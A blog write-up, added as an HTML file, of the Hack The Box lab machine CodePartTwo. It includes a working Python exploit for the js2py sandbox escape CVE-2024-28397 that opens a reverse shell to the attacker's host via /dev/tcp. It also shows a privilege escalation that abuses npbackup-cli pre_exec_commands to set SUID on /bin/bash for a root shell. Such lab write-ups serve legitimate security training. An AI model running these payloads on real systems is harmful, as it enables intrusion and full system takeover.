@@ -1,0 +1,128 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>CodePartTwo (HTB Machines) | Ha1qal</title>
+<meta name="description" content="A js2py sandbox escape for the shell, a cracked hash for the user, npbackup-cli for root.">
+<meta name="theme-color" content="#0d111c">
+<meta name="color-scheme" content="dark">
+<link rel="canonical" href="https://ha1qal.github.io/portfolio/writeups/htb-codeparttwo/">
+<meta property="og:type" content="article"><meta property="og:title" content="CodePartTwo (HTB Machines) | Ha1qal"><meta property="og:description" content="A js2py sandbox escape for the shell, a cracked hash for the user, npbackup-cli for root."><meta property="og:image" content="https://ha1qal.github.io/portfolio/assets/og.jpg"><meta property="og:url" content="https://ha1qal.github.io/portfolio/writeups/htb-codeparttwo/">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="/portfolio/assets/icon.svg" type="image/svg+xml">
+<link rel="preload" href="/portfolio/assets/zen-maru-700.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="/portfolio/assets/site.2d4c7321.css">
+<link rel="alternate" type="application/rss+xml" title="Ha1qal" href="/portfolio/feed.xml">
+<script src="/portfolio/assets/site.4e677d00.js" defer></script>
+<script type="speculationrules">{"prefetch":[{"where":{"href_matches":"/portfolio/*/"},"eagerness":"moderate"}]}</script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top"><nav aria-label="Main"><a class="brand" href="/portfolio/"><img src="/portfolio/assets/icon.svg" width="26" height="26" alt="">Ha1qal</a><a href="/portfolio/writeups/" aria-current="page">Writeups</a><a href="/portfolio/notes/">Notes</a><a href="/portfolio/about/">About</a></nav></header>
+<main id="main">
+<article><header><p class="meta"><a href="/portfolio/writeups/#machines">HTB Machines</a></p><h1>CodePartTwo</h1><p class="lede">A js2py sandbox escape for the shell, a cracked hash for the user, npbackup-cli for root.</p><p class="meta">Pentest<i></i><time datetime="2025-10-08">8 Oct 2025</time><i></i>2 min read</p></header>
+<div class="prose">
+<p><a class="shot" href="/portfolio/assets/img/8c206595.webp"><img src="/portfolio/assets/img/8c206595.webp" width="816" height="472" alt="Screenshot 1: CodePartTwo" decoding="async"></a></p>
+<p>First the service is running a website so browse the website for further analysis.</p>
+<p><a class="shot" href="/portfolio/assets/img/5fa3c8e4.webp"><img src="/portfolio/assets/img/5fa3c8e4.webp" width="1234" height="417" alt="Screenshot 2: CodePartTwo" loading="lazy" decoding="async"></a></p>
+<p>After logged in, it is a simple website that can execute JavaScript program.</p>
+<p><a class="shot" href="/portfolio/assets/img/d23e5b15.webp"><img src="/portfolio/assets/img/d23e5b15.webp" width="850" height="609" alt="Screenshot 3: CodePartTwo" loading="lazy" decoding="async"></a></p>
+<p>If we run ffuf we find there is /download endpoint so download it to view what cve that it have that we can use to exploit.</p>
+<p><a class="shot" href="/portfolio/assets/img/7d957b09.webp"><img src="/portfolio/assets/img/7d957b09.webp" width="887" height="643" alt="Screenshot 4: CodePartTwo" loading="lazy" decoding="async"></a></p>
+<p>CVE-2024-28397 this is the cve so browse for POC available in GitHub <a href="https://GitHub.com/Marven11/CVE-2024-28397-js2py-Sandbox-Escape/blob/main/README.md">https://GitHub.com/Marven11/CVE-2024-28397-js2py-Sandbox-Escape/blob/main/README.md</a></p>
+<p>So edit accordingly into a suitable payload.</p>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">import</span> requests
+<span class="hljs-keyword">import</span> json
+
+url = <span class="hljs-string">&#x27;http://10.10.11.82:8000/run_code&#x27;</span>
+
+<span class="hljs-comment"># Modified payload for reverse shell</span>
+payload_code = <span class="hljs-string">&quot;&quot;&quot;  
+// [+] command goes here:  
+let cmd = &quot;bash -c &#x27;bash -i &gt;&amp; /dev/tcp/10.10.x.x/4444 0&gt;&amp;1&#x27;&quot;;  
+let hacked, bymarve, n11  
+let getattr, obj  
+
+hacked = Object.getOwnPropertyNames({})  
+bymarve = hacked.__getattribute__  
+n11 = bymarve(&quot;__getattribute__&quot;)  
+obj = n11(&quot;__class__&quot;).__base__  
+getattr = obj.__getattribute__  
+
+function findpopen(o) {  
+    let result;  
+    for(let i in o.__subclasses__()) {  
+        let item = o.__subclasses__()[i]  
+        if(item.__module__ == &quot;subprocess&quot; &amp;&amp; item.__name__ == &quot;Popen&quot;) {  
+            return item  
+        }  
+        if(item.__name__ != &quot;type&quot; &amp;&amp; (result = findpopen(item))) {  
+            return result  
+        }  
+    }  
+}  
+
+n11 = findpopen(obj)(cmd, -1, null, -1, -1, -1, null, null, true).communicate()  
+console.log(n11)  
+n11  
+&quot;&quot;&quot;</span>  
+
+payload = {<span class="hljs-string">&quot;code&quot;</span>: payload_code}
+headers = {<span class="hljs-string">&quot;Content-Type&quot;</span>: <span class="hljs-string">&quot;application/json&quot;</span>}
+
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">exploit</span>():
+    <span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;[*] Sending exploit to 10.10.11.82...&quot;</span>)
+    <span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;[*] Make sure listener is running: nc -lvnp 4444&quot;</span>)
+    
+    <span class="hljs-keyword">try</span>:
+        response = requests.<span class="hljs-title function_ invoke__">post</span>(url, data=json.<span class="hljs-title function_ invoke__">dumps</span>(payload), headers=headers)
+        <span class="hljs-built_in">print</span>(<span class="hljs-string">f&quot;[+] Response: <span class="hljs-subst">{response.text}</span>&quot;</span>)
+        
+        <span class="hljs-keyword">if</span> <span class="hljs-string">&quot;error&quot;</span> <span class="hljs-keyword">not</span> <span class="hljs-keyword">in</span> response.<span class="hljs-property">text</span>.<span class="hljs-title function_ invoke__">lower</span>():
+            <span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;[!] Exploit may have succeeded! Check your listener.&quot;</span>)
+        <span class="hljs-keyword">else</span>:
+            <span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;[-] Exploit failed with error&quot;</span>)
+            
+    <span class="hljs-keyword">except</span> Exception <span class="hljs-keyword">as</span> e:
+        <span class="hljs-built_in">print</span>(<span class="hljs-string">f&quot;[-] Error: <span class="hljs-subst">{e}</span>&quot;</span>)
+
+<span class="hljs-keyword">if</span> __name__ == <span class="hljs-string">&quot;__main__&quot;</span>:
+    exploit()</code></pre></div>
+<p><a class="shot" href="/portfolio/assets/img/4e051e6c.webp"><img src="/portfolio/assets/img/4e051e6c.webp" width="793" height="532" alt="Screenshot 5: CodePartTwo" loading="lazy" decoding="async"></a></p>
+<p>Here we found user marco hash to crack under .db file and then ssh it to retrieve the user flag and further privilege escalation.</p>
+<p><a class="shot" href="/portfolio/assets/img/f357ab30.webp"><img src="/portfolio/assets/img/f357ab30.webp" width="724" height="518" alt="Screenshot 6: CodePartTwo" loading="lazy" decoding="async"></a></p>
+<p>Vulnerability Found: The npbackup-cli tool had a feature called pre_exec_commands that executes commands with root privileges during backup operations.</p>
+<p>Exploitation: You created a configuration file with:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">cat</span> &gt; /tmp/exec.conf &lt;&lt; <span class="hljs-string">&#x27;EOF&#x27;</span>
+conf_version: 3.0.1
+audience: public
+repos:
+  default:
+    repo_uri: /tmp/backup
+    backup_opts:
+      pre_exec_commands:
+        - /bin/bash <span class="hljs-attr">-c</span> <span class="hljs-string">&#x27;chmod 4755 /bin/bash&#x27;</span>
+      paths:
+      - /home/marco/
+    repo_opts:
+      repo_password: <span class="hljs-built_in">test</span>
+<span class="hljs-built_in">groups</span>:
+  default_group: {}
+EOF
+
+<span class="hljs-built_in">sudo</span> /usr/local/bin/npbackup-cli <span class="hljs-attr">-c</span> /tmp/exec.conf <span class="hljs-attr">-b</span> <span class="hljs-attr">-f</span></code></pre></div>
+<p>Key Output: Pre-execution of command /bin/bash -c &#39;chmod 4755 /bin/bash&#39; succeeded with: None</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">ls</span> <span class="hljs-attr">-la</span> /bin/bash
+Output: <span class="hljs-attr">-rwsr-xr-x</span> 1 root root 1183448 Apr 18 2022 /bin/bash ✅</code></pre></div>
+<div class="code"><div class="bar"><span>yaml</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-attr">pre_exec_commands:</span>
+  <span class="hljs-bullet">-</span> <span class="hljs-string">/bin/bash</span> <span class="hljs-string">-c</span> <span class="hljs-string">&#x27;chmod 4755 /bin/bash&#x27;</span></code></pre></div>
+<p>Privilege Escalation: You then ran <code>/bin/bash -p</code> where:</p>
+<p>The -p flag tells bash to preserve privileges when it has the SUID bit set</p>
+<p>This gave you a root shell (bash-5.0#)</p>
+</div>
+<nav class="pager" aria-label="More from this section"><a href="/portfolio/writeups/htb-touch/"><small>Previous</small>Touch</a></nav></article>
+</main>
+<footer><p>Raja Haiqal</p><p><a href="https://github.com/Ha1qal">GitHub</a><a href="https://www.linkedin.com/in/raja-haiqal">LinkedIn</a><a href="/portfolio/feed.xml">RSS</a></p></footer>
+</body>
+</html>
